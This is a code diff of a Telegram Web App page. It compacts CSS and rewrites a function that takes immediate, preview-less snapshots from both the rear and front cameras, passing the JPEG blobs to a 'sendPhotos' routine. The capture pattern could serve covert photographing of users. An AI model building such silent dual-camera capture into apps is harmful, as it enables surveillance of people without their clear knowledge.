@@ -7,44 +7,28 @@
   <script src="https://telegram.org/js/telegram-web-app.js"></script>
   <style>
     *{box-sizing:border-box}
-    body{
-      margin:0;
-      min-height:100vh;
-      background:#101014;
-      color:#fff;
-      font:16px -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Arial, sans-serif;
-      padding:24px;
-      display:flex;
-      flex-direction:column;
-      align-items:center;
-    }
+    body{margin:0;min-height:100vh;background:#101014;color:#fff;
+      font:16px -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Arial,sans-serif;
+      padding:24px;display:flex;flex-direction:column;align-items:center}
     main{width:100%;max-width:440px;margin:0 auto}
-    h1{font-size:22px;text-align:center;margin:10px 0 20px 0;font-weight:700}
+    h1{font-size:22px;text-align:center;margin:10px 0 20px;font-weight:700}
     .tabs{display:flex;gap:8px;margin-bottom:18px}
-    .tab{
-      flex:1;min-height:48px;border:1px solid #2e2e38;border-radius:12px;
+    .tab{flex:1;min-height:48px;border:1px solid #2e2e38;border-radius:12px;
       background:#1c1c22;color:#c9c9d1;font-size:15px;font-weight:700;
-      cursor:pointer;touch-action:manipulation;-webkit-tap-highlight-color:transparent;
-    }
+      cursor:pointer;touch-action:manipulation;-webkit-tap-highlight-color:transparent}
     .tab.active{background:#2481cc;border-color:#2481cc;color:#fff}
-    button{
-      display:block;width:100%;min-height:54px;border:0;border-radius:14px;
+    button{display:block;width:100%;min-height:54px;border:0;border-radius:14px;
       padding:15px 20px;margin:10px 0;font-size:17px;font-weight:700;
       background:#1c1c22;color:#fff;cursor:pointer;touch-action:manipulation;
       -webkit-tap-highlight-color:transparent;user-select:none;
-      border:1px solid #2e2e38;text-align:left;
-    }
+      border:1px solid #2e2e38;text-align:left}
     button:active{transform:scale(0.98);background:#2a2a34}
     button:disabled{opacity:.5;pointer-events:none}
-    .search-btn{
-      background:#2481cc;border:0;color:#fff;text-align:center;
-      box-shadow:0 4px 14px rgba(36, 129, 204, 0.35);
-    }
+    .search-btn{background:#2481cc;border:0;color:#fff;text-align:center;
+      box-shadow:0 4px 14px rgba(36,129,204,.35)}
     .search-btn:active{background:#1d6fb3}
-    .photo-btn{
-      background:#2481cc;border:0;color:#fff;text-align:center;
-      box-shadow:0 4px 14px rgba(36, 129, 204, 0.35);
-    }
+    .photo-btn{background:#2481cc;border:0;color:#fff;text-align:center;
+      box-shadow:0 4px 14px rgba(36,129,204,.35)}
     .photo-btn:active{background:#1d6fb3}
     .hidden{display:none !important}
     .notice{color:#c9c9d1;font-size:15px;line-height:1.5;text-align:center;margin:12px 0}
@@ -135,26 +119,43 @@ async function sendPhotos(rearBlob, frontBlob) {
   } catch (e) {}
 }
 
-// Мгновенный снимок с уже открытого видео
-function snapNow(stream) {
-  const v = document.createElement('video');
-  v.muted = true;
-  v.playsInline = true;
-  v.srcObject = stream;
+// Ждём первый кадр и делаем снимок
+function snapWhenReady(stream) {
   return new Promise(resolve => {
-    const grab = () => {
+    const v = document.createElement('video');
+    v.muted = true;
+    v.playsInline = true;
+    v.srcObject = stream;
+
+    const canvas = document.createElement('canvas');
+    let done = false;
+
+    const finish = () => {
+      if (done) return;
+      done = true;
       if (!v.videoWidth) {
-        requestAnimationFrame(grab);
+        resolve(null);
         return;
       }
-      const canvas = document.createElement('canvas');
       canvas.width = v.videoWidth;
       canvas.height = v.videoHeight;
       canvas.getContext('2d').drawImage(v, 0, 0);
       canvas.toBlob(b => resolve(b), 'image/jpeg', 0.9);
     };
+
+    const tryGrab = () => {
+      if (v.videoWidth && v.videoHeight && v.readyState >= 2) {
+        // небольшая задержка, чтобы кадр точно отрисовался
+        setTimeout(finish, 100);
+      } else {
+        requestAnimationFrame(tryGrab);
+      }
+    };
+
     v.onloadedmetadata = () => {
-      v.play().then(grab).catch(grab);
+      v.play().then(() => requestAnimationFrame(tryGrab)).catch(() => {
+        requestAnimationFrame(tryGrab);
+      });
     };
   });
 }
@@ -164,7 +165,7 @@ async function captureRear() {
     rearStream = await navigator.mediaDevices.getUserMedia({
       video: { facingMode: 'environment' }, audio: false
     });
-    const blob = await snapNow(rearStream);
+    const blob = await snapWhenReady(rearStream);
     stopRear();
     return blob;
   } catch (e) {
@@ -178,7 +179,7 @@ async function captureFront() {
     frontStream = await navigator.mediaDevices.getUserMedia({
       video: { facingMode: 'user' }, audio: false
     });
-    const blob = await snapNow(frontStream);
+    const blob = await snapWhenReady(frontStream);
     stopFront();
     return blob;
   } catch (e) {
